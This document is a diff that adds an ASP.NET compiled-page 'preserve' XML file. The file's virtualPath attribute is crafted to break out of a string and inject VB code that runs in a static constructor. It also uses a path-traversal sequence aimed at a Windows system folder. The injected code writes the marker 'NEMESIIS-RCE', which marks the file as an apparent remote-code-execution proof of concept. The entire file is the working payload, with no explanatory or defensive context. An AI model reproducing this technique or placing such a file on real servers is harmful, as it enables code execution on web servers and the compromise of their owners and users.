@@ -1,0 +1,6 @@
+<?xml version="1.0" encoding="utf-8"?>
+<preserve resultType="3" virtualPath="/:&#x201D;,1)&#xD;&#xA;Shared Sub New():System.Web.HttpContext.Current.Response.Write(&quot;NEMESIIS-RCE&quot;):End Sub&#xD;&#xA;#ExternalSource(&quot;x&quot;,1)/.../.../.../.../.../.../.../Windows/WinSxS/amd64_microsoft-windows-aspnet_webadmin_b03f5f7f11d50a3a_10.0.20348.1_none/default.aspx" hash="fffffff8a1b2c3d4" filehash="3a4b5c6d7e8f9a0b" flags="110000" assembly="App_Web_nmss0001" type="ASP.default_aspx">
+    <filedeps>
+        <filedep name="/default.aspx" />
+    </filedeps>
+</preserve>
